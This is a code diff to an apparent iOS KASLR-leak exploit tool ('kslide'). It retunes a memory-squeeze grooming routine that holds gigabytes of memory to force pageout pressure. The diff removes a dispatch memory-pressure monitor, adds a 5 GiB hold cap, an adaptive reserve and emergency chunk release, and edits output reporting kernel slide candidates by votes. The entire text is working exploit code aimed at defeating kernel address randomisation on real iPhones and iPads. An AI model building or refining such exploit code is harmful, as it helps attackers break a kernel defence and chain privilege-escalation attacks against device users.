@@ -19,7 +19,6 @@
  */
 #define _DARWIN_C_SOURCE
 #include <compression.h>
-#include <dispatch/dispatch.h>
 #include <errno.h>
 #include <fcntl.h>
 #include <mach-o/loader.h>
@@ -485,74 +484,16 @@ static double kstack_park(int n)
  * into the pageout scan, since iOS already keeps little memory free.
  * squeeze_hold() runs every groom tick and keeps the hold at that edge. */
 #define SQ_CHUNK (16u << 20)
-#define SQ_APP_MARGIN (384ull << 20)
+#define SQ_APP_MARGIN_MIN (384ull << 20)
+#define SQ_HOLD_MAX (5ull << 30)
+#define SQ_EMERGENCY_RELEASE_CHUNKS 16
 static void **sq;
 static volatile int sq_n;
 static int sq_cap;
+static size_t sq_app_margin = SQ_APP_MARGIN_MIN;
 static volatile int sustain_stop;
 static pthread_t sustain_tid;
 static int sustain_live;
-
-/* The app limit is not a safe bound by itself. An iPad with 12 GB gives an app
- * about 40% of RAM, but an iPhone with 8 GB gives it close to 80%, and taking
- * all of that at once gets the app killed by the system-wide jetsam within a
- * second. Measured on the 12 GB iPad: critical memory pressure is reported at
- * 3984 MB held and no frame chain ever arrives at that level, while 4608 MB
- * gives the slide in under a second. So the hold is taken in two steps: fast
- * up to the critical report, then 32 MB a tick, and it stops growing as soon
- * as frame chains are arriving. It is also capped at a share of physical
- * memory. */
-#define SQ_RAM_PERCENT 70
-#define SQ_PAST_CRITICAL_MB 640
-static volatile size_t sq_limit;        /* chunks */
-static volatile int sq_critical;
-static dispatch_source_t sq_pressure;
-
-static size_t sq_past_critical(void)
-{
-	unsigned mb = SQ_PAST_CRITICAL_MB;
-	const char *e = getenv("KSLIDE_SQ_PAST_MB");
-	if (e && atoi(e) >= 0)
-		mb = (unsigned)atoi(e);
-	return mb / (SQ_CHUNK >> 20);
-}
-
-static size_t sq_ram_limit(void)
-{
-	uint64_t mem = 0;
-	size_t ml = sizeof mem;
-	unsigned pct = SQ_RAM_PERCENT;
-	const char *e = getenv("KSLIDE_SQ_PERCENT");
-	if (e && atoi(e) > 0 && atoi(e) <= 90)
-		pct = (unsigned)atoi(e);
-	if (sysctlbyname("hw.memsize", &mem, &ml, NULL, 0) || !mem)
-		return SIZE_MAX;
-	return (size_t)(mem / 100 * pct / SQ_CHUNK);
-}
-
-static void sq_pressure_start(void)
-{
-	sq_critical = 0;
-	sq_pressure = dispatch_source_create(DISPATCH_SOURCE_TYPE_MEMORYPRESSURE, 0,
-		DISPATCH_MEMORYPRESSURE_NORMAL | DISPATCH_MEMORYPRESSURE_WARN |
-		DISPATCH_MEMORYPRESSURE_CRITICAL,
-		dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0));
-	if (!sq_pressure)
-		return;
-	dispatch_source_t src = sq_pressure;
-	dispatch_source_set_event_handler(src, ^{
-		if ((dispatch_source_get_data(src) & DISPATCH_MEMORYPRESSURE_CRITICAL) &&
-		    !sq_critical) {
-			/* Latched for this run: the hold may grow SQ_PAST_CRITICAL
-			 * beyond what it was at the first critical report. */
-			size_t stop = (size_t)sq_n + sq_past_critical();
-			if (stop < sq_limit)
-				sq_limit = stop;
-			sq_critical = 1;
-		}
-	});
-	dispatch_resume(src);
-}
 
 /* Walking held memory that pageout has compressed pulls it back in, which
  * keeps free pages low without growing the footprint. */
@@ -588,20 +529,41 @@ static void sq_fill(uint64_t *p, uint64_t x)
 		memcpy(p + o, p, 1u << 20);
 }
 
+/* The process-specific value is the number of bytes this app can allocate
+ * before iOS can terminate it for memory pressure. Devices that report at
+ * most 5 GiB keep the original 384 MiB reserve. A larger allowance increases
+ * only the reserve, so this app never plans to hold more than 5 GiB. This
+ * preserves the pressure needed by lower-memory devices and leaves tested
+ * 8 GiB devices about 1.5 GiB of headroom instead of filling their complete
+ * 6.5 GiB process allowance. */
+static size_t squeeze_margin(size_t available)
+{
+	size_t cap_margin = available > SQ_HOLD_MAX ?
+		available - SQ_HOLD_MAX : 0;
+	return cap_margin > SQ_APP_MARGIN_MIN ?
+		cap_margin : SQ_APP_MARGIN_MIN;
+}
+
 /* Returns the MB held. */
 static size_t squeeze(void)
 {
 	size_t avail = os_proc_available_memory();
 	if (!avail)
 		return 0;
-	sq_cap = (int)(avail / SQ_CHUNK) + 1;
-	sq_limit = sq_ram_limit();
-	sq_pressure_start();
+	sq_app_margin = squeeze_margin(avail);
+	if (avail <= sq_app_margin + SQ_CHUNK)
+		return 0;
+	size_t target = avail - sq_app_margin;
+	if (target > SQ_HOLD_MAX)
+		target = SQ_HOLD_MAX;
+	sq_cap = (int)(target / SQ_CHUNK);
+	if (sq_cap < 1)
+		return 0;
 	if (!(sq = calloc((size_t)sq_cap, sizeof *sq)))
 		return 0;
 	uint64_t x = 0x243F6A8885A308D3ull ^ (uint64_t)getpid();
-	while (sq_n < sq_cap && (size_t)sq_n < sq_limit &&
-	       os_proc_available_memory() > SQ_APP_MARGIN + SQ_CHUNK) {
+	while (sq_n < sq_cap &&
+	       os_proc_available_memory() > sq_app_margin + SQ_CHUNK) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p == MAP_FAILED)
@@ -611,6 +573,10 @@ static size_t squeeze(void)
 	}
 	sustain_stop = 0;
 	sustain_live = !pthread_create(&sustain_tid, NULL, sustain_thread, NULL);
+	printf("[*] squeeze: %zu MB held, %zu MB target headroom, "
+	       "%zu MB available\n",
+	       (size_t)sq_n * (SQ_CHUNK >> 20), sq_app_margin >> 20,
+	       os_proc_available_memory() >> 20);
 	return (size_t)sq_n * (SQ_CHUNK >> 20);
 }
 
@@ -622,13 +588,30 @@ static void squeeze_hold(void)
 	if (!sq)
 		return;
 	size_t avail = os_proc_available_memory();
-	if (avail < SQ_APP_MARGIN / 2 && sq_n > 0) {
-		pthread_mutex_lock(&sq_lock);
-		munmap(sq[--sq_n], SQ_CHUNK);
-		sq[sq_n] = NULL;
-		pthread_mutex_unlock(&sq_lock);
-	} else if (avail > SQ_APP_MARGIN + SQ_CHUNK && sq_n < sq_cap &&
-		   (size_t)sq_n < sq_limit) {
+	if (avail < sq_app_margin / 2 && sq_n > 0) {
+		/* os_proc_available_memory() reports bytes left before iOS can
+		 * terminate this app for memory pressure. The controller normally
+		 * keeps the target headroom selected above. If another process cuts
+		 * that below half, releasing only one 16 MiB chunk per 50 ms pass can
+		 * be too slow. Release at most 16 chunks, or 256 MiB, in this pass
+		 * and recheck after each chunk. The bound keeps a delayed accounting
+		 * update from discarding the complete KASLR pressure hold at once. */
+		int released = 0;
+		do {
+			pthread_mutex_lock(&sq_lock);
+			if (sq_n > 0) {
+				munmap(sq[--sq_n], SQ_CHUNK);
+				sq[sq_n] = NULL;
+				released++;
+			}
+			pthread_mutex_unlock(&sq_lock);
+			avail = os_proc_available_memory();
+		} while (avail < sq_app_margin / 2 && sq_n > 0 &&
+			 released < SQ_EMERGENCY_RELEASE_CHUNKS);
+		printf("[*] squeeze: released %u MB under memory pressure, "
+		       "%zu MB available\n",
+		       (unsigned)released * (SQ_CHUNK >> 20), avail >> 20);
+	} else if (avail > sq_app_margin + SQ_CHUNK && sq_n < sq_cap) {
 		uint64_t *p = mmap(NULL, SQ_CHUNK, PROT_READ | PROT_WRITE,
 				   MAP_PRIVATE | MAP_ANON, -1, 0);
 		if (p != MAP_FAILED) {
@@ -648,12 +631,6 @@ static void squeeze_release(void)
 	if (sustain_live)
 		pthread_join(sustain_tid, NULL);
 	sustain_live = 0;
-	if (sq_pressure) {
-		dispatch_source_cancel(sq_pressure);
-		dispatch_release(sq_pressure);
-		sq_pressure = NULL;
-	}
-	sq_critical = 0;
 	for (int i = 0; i < sq_n; i++)
 		munmap(sq[i], SQ_CHUNK);
 	sq_n = 0;
@@ -907,9 +884,8 @@ static int kslide_main(int argc, char **argv)
 		       (unsigned long long)(mem >> 20), os_proc_available_memory() >> 20);
 	}
 	size_t held = squeeze();
-	printf("[*] groom: %.2fs: %d stacks parked for %.0f ms, %zu MB held%s\n",
-	       now() - t0, park_n, held_s * 1000, held,
-	       sq_critical ? " (critical memory pressure reached)" : "");
+	printf("[*] groom: %.2fs: %d stacks parked for %.0f ms, %zu MB held\n",
+	       now() - t0, park_n, held_s * 1000, held);
 
 	double last = t0, elapsed = 0;
 	uint32_t best = 0, v1 = 0, v2 = 0;
@@ -956,11 +932,10 @@ static int kslide_main(int argc, char **argv)
 		fired = v1 >= MIN_VOTES && v1 >= 2 * v2;
 		if (fired || now() - last >= 2) {
 			printf("    %6.1fs  %llu %ss  %llu pages  %llu with a frame chain  "
-			       "best 0x%llx, %u votes to %u  (%d ticks, %d parks, %d MB held%s)\n", elapsed,
+			       "best 0x%llx, %u votes to %u  (%d ticks, %d parks)\n", elapsed,
 			       (unsigned long long)runs, leak_unit, (unsigned long long)pages,
 			       (unsigned long long)cp, (unsigned long long)best * SLIDE_ALIGN,
-			       v1, v2, g_ticks, g_parks, sq_n * (int)(SQ_CHUNK >> 20),
-			       sq_critical ? ", critical" : "");
+			       v1, v2, g_ticks, g_parks);
 			last = now();
 		}
 	}
